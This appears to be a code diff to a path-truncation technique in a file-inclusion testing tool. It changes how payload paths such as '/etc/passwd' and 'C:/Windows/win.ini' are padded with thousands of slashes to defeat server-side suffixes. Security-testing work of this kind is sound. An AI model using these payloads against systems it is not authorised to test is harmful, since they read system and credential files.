@@ -84,6 +84,12 @@ class SuffixTruncationTechnique(BaseTechnique):
         return None
 
     def _test_long_path(self, entry, idx, parts, http_method, param_name, cfg, os_name):
+        # Skip payloads without path separators — truncation needs slashes to pad
+        if os_name == 'linux' and '/' not in entry.path:
+            return None
+        if os_name == 'windows' and '/' not in entry.path and '\\' not in entry.path:
+            return None
+
         high, low = self._get_range(cfg, os_name)
         if high is None:
             return None
@@ -161,28 +167,31 @@ class SuffixTruncationTechnique(BaseTechnique):
             return self.WINDOWS_DEFAULT_RANGE
 
     def _pad_linux(self, path, slash_count):
-        """Pad a Linux path by prepending ``/`` characters.
+        """Pad a Linux path by inserting slashes at the first ``/`` found.
 
-        ``/etc/passwd`` with count 4096 → ``////...(4096 slashes)...////etc/passwd``.
-        Multiple consecutive ``/`` are normalized by the OS to a single ``/``.
+        ``/etc/passwd``  → ``////...(4096 slashes)...////etc/passwd``
+        ``etc/passwd``   → ``etc////...(4096 slashes)...////passwd``
         """
-        body = path.lstrip('/')
-        return '/' * slash_count + body
+        idx = path.index('/')
+        return path[:idx] + '/' * slash_count + path[idx + 1:]
 
     def _pad_windows(self, path, slash_count):
-        r"""Pad a Windows path by inserting slashes after the drive letter.
+        r"""Pad a Windows path by inserting slashes at the first separator found.
 
-        ``C:/Windows/win.ini``  with count 256 → ``C:///...(256 slashes)...///Windows/win.ini``
-        ``C:\Windows\win.ini`` with count 256 → ``C:\\\...(256 backslashes)...\\\Windows\win.ini``
+        ``C:/Windows/win.ini``   → ``C:///...///Windows/win.ini``
+        ``C:\Windows\win.ini``   → ``C:\\\...\\\Windows\win.ini``
+        ``windows/win.ini``      → ``windows///...///win.ini``
+        ``windows\win.ini``      → ``windows\\\...\\\win.ini``
         """
-        if len(path) >= 3 and path[1] == ':':
-            drive = path[:2]        # 'C:'
-            sep = path[2]           # '/' or '\'
-            body = path[3:]         # 'Windows/win.ini'
-            return drive + sep * slash_count + body
+        slash_pos = path.find('/')
+        backslash_pos = path.find('\\')
 
-        # Fallback: relative Windows path
-        return path
+        if backslash_pos != -1 and (slash_pos == -1 or backslash_pos < slash_pos):
+            idx, sep = backslash_pos, '\\'
+        else:
+            idx, sep = slash_pos, '/'
+
+        return path[:idx] + sep * slash_count + path[idx + 1:]
 
     def _detect_os(self, cfg, os_name):
         if cfg.os_type == 'all':
